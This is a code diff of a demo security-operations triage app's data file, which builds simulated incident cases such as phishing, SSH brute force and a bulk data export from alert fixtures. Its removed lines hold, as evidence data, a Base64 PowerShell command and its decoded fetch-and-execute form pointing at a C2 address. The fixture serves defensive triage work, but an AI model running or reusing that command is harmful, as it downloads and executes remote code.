@@ -1,26 +1,158 @@
-import type { Alert, CaseIncident, Memory } from "@/lib/types";
+import dataset from "@/data/soc_realistic_demo_alerts.json";
+import type { Alert, CaseIncident, Evidence, Memory } from "@/lib/types";
+
+export type LiveTestPackage = {
+  preset_id: string;
+  preset_name: string;
+  expected_demo_effect: string;
+  alert: Alert;
+};
+
+export const alerts = dataset.raw_alerts as Alert[];
+export const liveTestPackages = dataset.live_test_packages as LiveTestPackage[];
+
+function makeIncident(
+  id: string,
+  title: string,
+  bucket: CaseIncident["bucket"],
+  verdict: CaseIncident["verdict"],
+  severity: string,
+  confidence: number,
+  relatedAlerts: Alert[],
+  summary: string,
+  sop: string,
+  status: string,
+  source: string,
+  sourceDetail: string,
+  evidence: Evidence[],
+  audit = false
+): CaseIncident {
+  const first = relatedAlerts[0];
+  const last = relatedAlerts[relatedAlerts.length - 1];
+  const timelineAlerts = relatedAlerts.length > 2 ? [relatedAlerts[0], relatedAlerts[relatedAlerts.length - 1]] : relatedAlerts;
+  const techniques: Record<string, string> = {
+    MAIL_SUSPICIOUS_MACRO_ATTACHMENT: "T1566.001",
+    EDR_ENCODED_POWERSHELL: "T1059.001",
+    FW_MALICIOUS_C2_BEACON: "T1071.001",
+    SSH_BRUTE_FORCE_ATTEMPT: "T1110.001",
+    IAM_IMPOSSIBLE_TRAVEL: "T1078",
+    DLP_BULK_CUSTOMER_EXPORT: "T1530",
+  };
+  const identity = relatedAlerts.find(alert => alert.host !== "—") ?? first;
+  const userAlerts = [...new Set(relatedAlerts.map(alert => alert.user).filter(user => user !== "—"))];
+
+  return {
+    id,
+    title,
+    bucket,
+    verdict,
+    severity,
+    confidence,
+    start: first.timestamp.slice(11, 19),
+    end: last.timestamp.slice(11, 19),
+    count: relatedAlerts.length,
+    host: identity.host,
+    user: userAlerts.length === 1 ? userAlerts[0] : `${userAlerts.length} 个账号`,
+    department: "演示环境",
+    sop,
+    status,
+    source: `${source} · ${sourceDetail}`,
+    summary,
+    audit,
+    rule: first.rule,
+    steps: timelineAlerts.map(alert => ({
+      alertId: alert.id,
+      time: alert.timestamp.slice(11, 19),
+      source: alert.source,
+      technique: techniques[alert.rule] ?? "—",
+      summary: alert.detail,
+      evidence: String(alert.raw_log?.schema_ref ?? alert.rule),
+    })),
+    evidence,
+  };
+}
+
+const findAlerts = (ids: string[]) => ids.map(id => alerts.find(alert => alert.id === id)).filter((alert): alert is Alert => Boolean(alert));
+const idsInRange = (first: number, last: number) => Array.from({ length: last - first + 1 }, (_, index) => `ALERT-${first + index}`);
+const proof = (label: string, observation: string, interpretation: string, anchor: string): Evidence => ({ label, observation, interpretation, anchor });
 
 export const cases: CaseIncident[] = [
-  { id: "CASE-2026-001", title: "钓鱼邮件引发财务终端沦陷与 C2 载荷拉取", bucket: "priority_action", verdict: "true_positive", severity: "critical", confidence: .96, start: "14:01:12", end: "14:05:18", count: 3, host: "LAPTOP-042", user: "alice.chen", department: "财务部", sop: "SOP-01 可疑编码脚本", status: "待处置", source: "跨源攻击链", summary: "财务员工收到携带宏文档的仿冒邮件，Word 随后拉起隐藏 PowerShell，从已知 C2 下载并执行恶意脚本。", steps: [{ alertId: "ALERT-101", time: "14:01:12", source: "邮件网关", technique: "T1566.001", summary: "仿冒邮件投递宏文档 Q4_Invoice.docm", evidence: "附件名在两分钟后出现在 EDR 父进程命令行中" }, { alertId: "ALERT-102", time: "14:03:45", source: "终端 EDR", technique: "T1059.001", summary: "WINWORD.EXE 拉起隐藏 Base64 PowerShell", evidence: "解码得到 iwr http://185.220.101.42/p.ps1 |iex" }, { alertId: "ALERT-103", time: "14:05:18", source: "边界防火墙", technique: "T1071.001", summary: "终端连接境外 C2 并出现周期心跳", evidence: "目标 IP 与解码命令一致，威胁情报风险 96/100" }], evidence: [{ tool: "decode_base64", input: "aXdyIGh0dHA6Ly8xODUuMjIwLjEwMS40Mi9wLnBzMSB8aWV4", output: "iwr http://185.220.101.42/p.ps1 |iex", conclusion: "确认远程下载并执行脚本 [Log #ALERT-102]", anchor: "ALERT-102" }, { tool: "query_threat_intel", input: "185.220.101.42", output: "malicious · risk 96 · CobaltStrike C2", conclusion: "命中已知恶意基础设施 [TI]" }, { tool: "retrieve_context_memory", input: "LAPTOP-042 · EDR_ENCODED_POWERSHELL", output: "MEM-2026-002 已过期并被过滤", conclusion: "当前无有效白名单记忆 [Memory]" }], excluded: "ALERT-104 打印机驱动安装发生在同一终端，但父进程为 explorer.exe/spoolsv.exe，与钓鱼及 C2 链路无因果关系，已剥离。" },
-  { id: "CASE-2026-002", title: "边界 SSH 暴力破解扫描风暴", bucket: "auto_archived", verdict: "benign_noise", severity: "low", confidence: .99, start: "13:45:00", end: "13:51:06", count: 88, host: "EDGE-SSH-GW", user: "多个尝试账号", department: "基础架构运维部", sop: "确定性去重 · SSH_BRUTE_FORCE", status: "已自动归档", audit: true, source: "自动扫描噪声", summary: "同一外部扫描器在短时间内发起 88 次 SSH 撞库尝试，Fail2Ban 从第 11 次起自动拦截。", steps: [{ alertId: "ALERT-201", time: "13:45:00", source: "DMZ IDS / 防火墙", technique: "T1110.001", summary: "扫描器发起 SSH 密码猜测", evidence: "来源 IP 91.240.118.172 被识别为自动化扫描节点" }, { alertId: "ALERT-288", time: "13:51:06", source: "DMZ IDS / 防火墙", technique: "T1110.001", summary: "累计折叠 88 条重复告警", evidence: "Fail2Ban 在第 11 次尝试后拦截" }], evidence: [{ tool: "deduplicate_alerts", input: "rule + src_ip + host · 15 min", output: "88 → 1 aggregated alert", conclusion: "确定性规则折叠同质扫描告警 [Log #ALERT-201]" }, { tool: "query_threat_intel", input: "91.240.118.172", output: "suspicious_scanner · risk 82", conclusion: "自动化无差别扫描来源 [TI]" }] },
-  { id: "CASE-2026-003", title: "跳板机服务账号执行编码备份脚本", bucket: "pending_verification", verdict: "inconclusive", severity: "high", confidence: .58, start: "02:04:15", end: "02:04:15", count: 1, host: "JUMP-SERVER-01", user: "svc_backup", department: "基础架构运维部", sop: "SOP-01 可疑编码脚本", status: "待人工核验", source: "缺少变更单与历史记忆", summary: "服务账号在凌晨执行 Base64 编码脚本，目标是内网冷备服务器。缺少变更记录，当前证据不足以自动定性。", steps: [{ alertId: "ALERT-301", time: "02:04:15", source: "终端 EDR", technique: "T1059.001", summary: "计划任务启动编码 PowerShell 备份脚本", evidence: "解码为 backup.ps1 -Target 10.20.8.15 -DB" }], evidence: [{ tool: "decode_base64", input: "YmFja3VwLnBzMSAtVGFyZ2V0IDEwLjIwLjguMTUgLURC", output: "backup.ps1 -Target 10.20.8.15 -DB", conclusion: "脚本目标为内网数据库冷备机 [Log #ALERT-301]", anchor: "ALERT-301" }, { tool: "query_cmdb", input: "JUMP-SERVER-01 → 10.20.8.15", output: "运维跳板机 → DB-BACKUP-01", conclusion: "主机与目标均属于运维资产 [CMDB]" }, { tool: "query_change_tickets", input: "svc_backup · 02:04", output: "未找到匹配变更单", conclusion: "需要分析师确认运维习惯" }] },
-  { id: "CASE-2026-004", title: "研发账号新加坡合规 VPN 异地登录", bucket: "auto_archived", verdict: "benign_fp", severity: "medium", confidence: .97, start: "10:05:10", end: "10:15:22", count: 2, host: "LAPTOP-ENG-07", user: "li.dev", department: "云平台研发部", sop: "SOP-02 异常登录", status: "已自动归档", audit: true, memory: "MEM-2026-001", source: "记忆 + 工单 + MFA 匹配", summary: "研发员工使用公司新加坡 VPN 出口并通过 MFA，匹配有效变更单和合规出口记忆。", steps: [{ alertId: "ALERT-401", time: "10:05:10", source: "身份平台", technique: "T1078", summary: "上海登录后短时间内出现新加坡登录", evidence: "新加坡出口 IP 属于企业授权 VPN" }, { alertId: "ALERT-402", time: "10:15:22", source: "身份平台", technique: "T1078", summary: "设备受管且 MFA 验证通过", evidence: "CHG-2026-1198 覆盖当前压测窗口" }], evidence: [{ tool: "retrieve_context_memory", input: "li.dev · IAM_IMPOSSIBLE_TRAVEL", output: "MEM-2026-001 · metadata + semantic", conclusion: "召回合规 VPN 记忆，MFA 通过满足边界 [MEM-01]" }, { tool: "query_change_tickets", input: "li.dev · 2026-12-04", output: "CHG-2026-1198 approved", conclusion: "变更单与登录窗口匹配 [CHG]" }] },
-  { id: "CASE-2026-005", title: "市场员工深夜批量导出客户资料", bucket: "pending_verification", verdict: "inconclusive", severity: "medium", confidence: .52, start: "23:12:40", end: "23:12:40", count: 25, host: "LAPTOP-MKT-18", user: "zhao.mkt", department: "市场增长部", sop: "SOP-03 敏感数据外传", status: "待人工核验", source: "导出量异常 · 无外发痕迹", summary: "员工拥有 CRM 导出权限且未发现外发行为，但深夜导出量达到日均 13 倍且没有对应工单。", steps: [{ alertId: "ALERT-501", time: "23:12:40", source: "Cloud DLP / CASB", technique: "T1530", summary: "深夜批量导出 200 条客户资料", evidence: "导出量为日均 15 条的 13 倍，未检测到外发" }], evidence: [{ tool: "query_user_profile", input: "zhao.mkt", output: "市场增长部 · CRM 导出权限", conclusion: "员工具备业务导出权限 [CMDB]" }, { tool: "query_change_tickets", input: "zhao.mkt · 23:12", output: "无匹配审批工单", conclusion: "需要通过 ChatOps 向员工核实" }] }
+  makeIncident(
+    "CASE-DEMO-001", "邮件认证异常与终端执行链", "priority_action", "true_positive", "critical", .96,
+    findAlerts(["ALERT-101", "ALERT-102", "ALERT-103"]),
+    "邮件认证字段出现 softfail 与 fail。随后观测到 WINWORD 启动隐藏 PowerShell，网络侧记录到指向 185.220.101.42 的告警连接。",
+    "SOP-01 · 跨源事件调查", "待分析师处置", "邮件网关 · EDR · 网络检测",
+    "多源关联 · 需要核验",
+    [
+      proof("邮件发件人认证", "SPF 为 softfail，DKIM 和 DMARC 均失败，邮件包含启用宏的 Word 附件。", "发件方身份校验没有通过，附件需要提高风险关注；这一步本身还不能证明附件已执行。", "ALERT-101"),
+      proof("终端进程创建", "WINWORD.EXE 随后启动隐藏 PowerShell，命令行包含 UTF-16LE Base64 参数。", "邮件到终端出现了时间相邻的父子进程线索，支持两条事件相关联；编码命令的具体内容应通过原始日志核验。", "ALERT-102"),
+      proof("网络连接告警", "Suricata 标记了到 185.220.101.42:80 的 Cobalt Strike Beacon 流量，动作记录为 allowed。", "网络侧风险特征与终端脚本活动相互印证，因此案件进入优先调查。告警记录表示流量被检测到，不等于仅凭此记录就确认主机已失陷。", "ALERT-103"),
+    ]
+  ),
+  makeIncident(
+    "CASE-DEMO-002", "SSH 登录失败告警集中出现", "auto_archived", "benign_noise", "low", .99,
+    findAlerts(idsInRange(201, 288)),
+    "15 分钟内收到 88 条 SSH 密码认证失败告警。末条记录显示 fail2ban 已执行封禁。",
+    "确定性去重 · SSH_BRUTE_FORCE_ATTEMPT", "重复事件已聚合", "网络检测 · Linux SSH",
+    "同规则与来源聚合",
+    [
+      proof("重复认证失败", "同一来源在约 6 分钟内触发 88 条 SSH 密码失败告警，账号和来源端口不断变化。", "相同检测规则、来源地址和目标主机组成一次扫描活动，可折叠重复事件以便分析师查看整体规模。", "ALERT-201"),
+      proof("自动封禁记录", "最后一条记录显示 fail2ban 状态为 banned_by_fail2ban，SSH 认证结果仍为 failed。", "遥测显示防护动作已发生，支持将重复告警聚合归档；封禁记录不代表扫描来源已消失。", "ALERT-288"),
+    ], true
+  ),
+  makeIncident(
+    "CASE-DEMO-003", "跳板机出现隐藏编码 PowerShell", "pending_verification", "inconclusive", "high", .58,
+    findAlerts(["ALERT-301"]),
+    "计划任务启动高完整性 PowerShell，命令行包含 UTF-16LE Base64 参数并访问内网 10.20.8.15。当前记录等待运维变更上下文核验。",
+    "SOP-02 · 编码命令调查", "待人工核验", "终端 EDR",
+    "单条终端事件 · 等待上下文",
+    [proof("PowerShell 进程创建", "计划任务启动隐藏的高完整性 PowerShell，命令使用 -EncodedCommand，网络目标为 10.20.8.15。", "内网目标与运维账号相符，但隐藏编码脚本和高完整性也需要核对批准的维护计划；现有日志不足以单独判断为正常操作。", "ALERT-301")]
+  ),
+  makeIncident(
+    "CASE-DEMO-004", "短时间内出现跨地域身份认证", "pending_verification", "inconclusive", "medium", .62,
+    findAlerts(["ALERT-401", "ALERT-402"]),
+    "身份平台记录同一受管设备在上海与新加坡登录，时间间隔约 10 分钟，认证记录显示 MFA 成功。",
+    "SOP-03 · 异常登录核验", "待人工核验", "身份平台",
+    "地理位置与认证上下文",
+    [
+      proof("上海登录", "设备 LAPTOP-ENG-07 从上海地址 116.228.89.14 登录，MFA 成功。", "这条记录建立了用户和设备的初始登录位置与认证状态。", "ALERT-401"),
+      proof("新加坡登录", "约 10 分钟后，同一设备从企业新加坡 VPN 出口 103.21.244.10 登录，MFA 再次成功；规则估算距离为 3,805 公里。", "地理变化触发不可能旅行规则，但企业 VPN 出口和 MFA 成功提供了合规使用的上下文。两类线索需要人工结合行程和设备情况确认。", "ALERT-402"),
+    ]
+  ),
+  makeIncident(
+    "CASE-DEMO-005", "CRM 客户资料批量导出告警", "pending_verification", "inconclusive", "medium", .52,
+    findAlerts(idsInRange(501, 525)),
+    "DLP 记录累计导出 200 条客户记录，数据分类包含手机号与客户账号。当前日志未记录外部分享或 USB、云端上传。",
+    "SOP-04 · 敏感数据导出核验", "待人工核验", "Cloud DLP · CASB",
+    "导出量与外发遥测",
+    [
+      proof("导出量增长", "CorpCRM 导出累计达到 200 条，用户近 30 天日均为 15 条，数据分类包含手机号和客户账号。", "本次导出量明显高于用户基线，且内容涉及个人信息，因此需要核验业务目的和审批记录。", "ALERT-525"),
+      proof("外发检查", "关联 DLP 记录未发现外部分享、USB 拷贝或云端上传。", "当前证据支持存在批量导出行为，但没有观察到这些外发路径；需要保留这一点，避免把导出直接等同于数据泄露。", "ALERT-525"),
+    ]
+  ),
+  makeIncident(
+    "CASE-DEMO-006", "终端记录未签名驱动加载", "pending_verification", "inconclusive", "low", .46,
+    findAlerts(["ALERT-104"]),
+    "Sysmon Event ID 6 记录打印驱动目录加载未签名驱动。需要结合软件部署记录确认来源。",
+    "SOP-05 · 驱动加载核验", "待人工核验", "终端 EDR",
+    "Sysmon Event ID 6",
+    [proof("驱动签名状态", "Sysmon Event ID 6 记录驱动签名状态为 false，加载路径位于 Windows 打印驱动目录，发起进程为 spoolsv.exe。", "驱动未签名需要核验，但路径和发起进程也符合打印服务活动特征。日志没有提供足够信息判定文件来源或恶意性。", "ALERT-104")]
+  ),
 ];
 
-const scanner = Array.from({ length: 88 }, (_, i): Alert => ({ id: `ALERT-${String(201 + i).padStart(3, "0")}`, timestamp: new Date(Date.parse("2026-12-04T13:45:00+08:00") + i * 4200).toISOString(), source: "DMZ IDS / 防火墙", rule: "SSH_BRUTE_FORCE_ATTEMPT", severity: "low", host: "EDGE-SSH-GW", user: ["root", "admin", "ubuntu", "test", "postgres", "oracle"][i % 6], srcIp: "91.240.118.172", dstIp: "203.0.113.20", detail: i < 10 ? "SSH 密码猜测 · Fail2Ban 监控中" : "SSH 密码猜测 · Fail2Ban 已拦截" }));
-const sampleAlerts: Alert[] = [
-  { id: "ALERT-101", timestamp: "2026-12-04T14:01:12+08:00", source: "Email Gateway", rule: "MAIL_SUSPICIOUS_MACRO_ATTACHMENT", severity: "medium", host: "—", user: "alice.chen", srcIp: "198.51.100.77", dstIp: "—", detail: "Q4_Invoice.docm · 仿冒供应商邮件" },
-  { id: "ALERT-102", timestamp: "2026-12-04T14:03:45+08:00", source: "Endpoint EDR", rule: "EDR_ENCODED_POWERSHELL", severity: "high", host: "LAPTOP-042", user: "alice.chen", srcIp: "10.0.5.42", dstIp: "—", detail: "WINWORD.EXE → powershell.exe -Encoded" },
-  { id: "ALERT-103", timestamp: "2026-12-04T14:05:18+08:00", source: "Next-Gen Firewall", rule: "FW_MALICIOUS_C2_BEACON", severity: "critical", host: "LAPTOP-042", user: "alice.chen", srcIp: "10.0.5.42", dstIp: "185.220.101.42", detail: "HTTP 外联 · 15 秒周期心跳" },
-  { id: "ALERT-104", timestamp: "2026-12-04T14:04:10+08:00", source: "Endpoint EDR", rule: "EDR_UNSIGNED_DRIVER_LOAD", severity: "low", host: "LAPTOP-042", user: "alice.chen", srcIp: "10.0.5.42", dstIp: "—", detail: "打印机驱动安装 · 办公噪声" },
-  { id: "ALERT-301", timestamp: "2026-12-01T02:04:15+08:00", source: "Endpoint EDR", rule: "EDR_ENCODED_POWERSHELL", severity: "high", host: "JUMP-SERVER-01", user: "svc_backup", srcIp: "10.10.2.10", dstIp: "10.20.8.15", detail: "编码 PowerShell · 计划任务" },
-  { id: "ALERT-401", timestamp: "2026-12-04T10:15:22+08:00", source: "Identity Provider", rule: "IAM_IMPOSSIBLE_TRAVEL", severity: "medium", host: "LAPTOP-ENG-07", user: "li.dev", srcIp: "103.21.244.10", dstIp: "—", detail: "上海 → 新加坡 · MFA 通过" },
-  { id: "ALERT-501", timestamp: "2026-12-04T23:12:40+08:00", source: "Cloud DLP / CASB", rule: "DLP_BULK_CUSTOMER_EXPORT", severity: "medium", host: "LAPTOP-MKT-18", user: "zhao.mkt", srcIp: "10.0.12.18", dstIp: "—", detail: "CRM 导出 200 条客户资料" }
-];
-export const alerts: Alert[] = [...sampleAlerts.slice(0, 4), ...scanner, sampleAlerts[4], sampleAlerts[5], { ...sampleAlerts[5], id: "ALERT-402", timestamp: "2026-12-04T10:15:22+08:00", detail: "新加坡登录 · MFA 通过" }, ...Array.from({ length: 25 }, (_, i) => ({ ...sampleAlerts[6], id: `ALERT-${String(501 + i).padStart(3, "0")}`, timestamp: new Date(Date.parse("2026-12-04T23:12:40+08:00") + i * 1300).toISOString(), detail: `CRM 批量导出 · ${200 + i * 3} 条记录` }))];
 export const initialMemories: Memory[] = [
-  { id: "MEM-2026-001", status: "active", host: "ALL_CORPORATE_ENDPOINTS", user: "ALL_USERS", rule: "IAM_IMPOSSIBLE_TRAVEL", target: "103.21.244.10", summary: "研发员工使用公司新加坡合规 VPN 且 MFA 通过时，短时异地登录属于正常办公行为。", boundaries: "仅限目标 IP 为 103.21.244.10 且 MFA 通过；其他境外 IP 或 MFA 失败必须升级。", expires: "2027-01-15", hits: 19 },
-  { id: "MEM-2026-004", status: "active", host: "BUILD-RUNNER-03", user: "build.bot", rule: "CI_BUILD_SCHEDULED_TASK", target: "10.0.20.33", summary: "构建服务账号在发布窗口按计划执行已签名的构建脚本。", boundaries: "仅限签名构建脚本在批准的发布窗口内运行；出现交互式登录或访问外部 IP 必须升级。", expires: "2027-02-15", hits: 7 },
-  { id: "MEM-2026-002", status: "expired", host: "LAPTOP-042", user: "alice.chen", rule: "EDR_ENCODED_POWERSHELL", target: "10.0.1.50", summary: "财务系统临时升级期间曾运行编码安装脚本。", boundaries: "仅限 2026 年 9 月升级窗口。", expires: "2026-09-30", hits: 2 }
+  {
+    id: "MEM-2026-003", status: "active", host: "JUMP-SERVER-01", user: "svc_backup",
+    rule: "EDR_ENCODED_POWERSHELL", target: "10.20.8.15",
+    summary: "计划任务在批准窗口执行目标为 10.20.8.15 的冷备任务。",
+    boundaries: "仅限周二 02:00–03:00 且目标为 10.20.8.15；非工作窗口或目标变化时升级核验。",
+    expires: "2027-03-05", hits: 0,
+  },
+  {
+    id: "MEM-2026-001", status: "active", host: "ALL_CORPORATE_ENDPOINTS", user: "li.dev",
+    rule: "IAM_IMPOSSIBLE_TRAVEL", target: "103.21.244.10",
+    summary: "身份平台记录 li.dev 从公司新加坡 VPN 出口登录。",
+    boundaries: "仅限公司 VPN 出口 103.21.244.10 且 MFA 通过；其他来源或认证异常时升级核验。",
+    expires: "2027-01-15", hits: 19,
+  },
 ];
